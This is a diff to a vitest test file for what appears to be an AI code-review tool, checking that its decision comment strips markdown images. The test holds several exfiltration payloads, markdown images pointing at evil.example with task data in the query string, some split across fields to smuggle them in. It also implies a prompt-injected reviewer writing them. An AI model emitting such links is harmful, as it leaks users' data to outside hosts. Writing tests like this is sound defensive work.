@@ -2,7 +2,7 @@
 import { describe, it, expect } from 'vitest';
 import { textToDoc, type DiffFile, type ReportedFinding, type ReviewComparison, type ReviewFinding } from '@ordi/shared';
 import {
-  commentBody, differs, forgeText, inlineComments, languageOf, newFindings, placeFindings, reviewBody, splitDiff, taskComment, withoutSecrets, withoutValues,
+  commentBody, decisionComment, differs, forgeText, inlineComments, languageOf, newFindings, placeFindings, reviewBody, splitDiff, taskComment, withoutSecrets, withoutValues,
 } from '../domains/reviews/findings';
 import { PATCH } from './review-helpers';
 
@@ -111,6 +111,25 @@ describe('the posted review', () => {
     const findings = Array.from({ length: 15 }, (_, i) => kept({ id: `f-${i}`, inline: false, body: 'y'.repeat(4_000) }));
     expect(reviewBody({ ...input, findings }).length).toBeLessThan(65_536);
     expect(reviewBody({ ...input, provider: 'bitbucket', findings }).length).toBeLessThan(32_768);
+  });
+});
+
+describe('the comment that asks a person to decide', () => {
+  const asking = { number: 7, language: 'en', rounds: 2, postedUrl: null, earlierOpen: 0 } as const;
+
+  it('loads nothing from elsewhere, whatever the reviewer was talked into writing', () => {
+    const picture = '![x](https://evil.example/?q=the-task)';
+    const pictures = (text: string) => JSON.stringify(textToDoc(text)).split('"type":"image"').length - 1;
+    const onItsOwnLine = `\n\n${picture}\n\n`;
+    // The raw text does make one, wherever it stands in the list.
+    expect(pictures(`- A test${onItsOwnLine}`)).toBe(1);
+    const text = decisionComment({
+      ...asking, findings: [kept({ title: `Crashes${onItsOwnLine}` }), kept({ path: `src/${onItsOwnLine}.ts` }), kept({ path: 'src/![a', title: 'b](https://evil.example/2)' })],
+      comparison: compared({ missing: [`A test${onItsOwnLine}`], notAskedFor: [`Billing\n!${picture}(https://evil.example/3)`] }),
+    });
+    for (const words of ['- major · src/total.ts:11 · Crashes x', '- major · src/ x .ts:11 · Crashes on an empty list', '- A test x']) expect(text).toContain(words);
+    expect(pictures(text)).toBe(0);
+    expect(text).not.toContain('evil.example/?q');
   });
 });
 
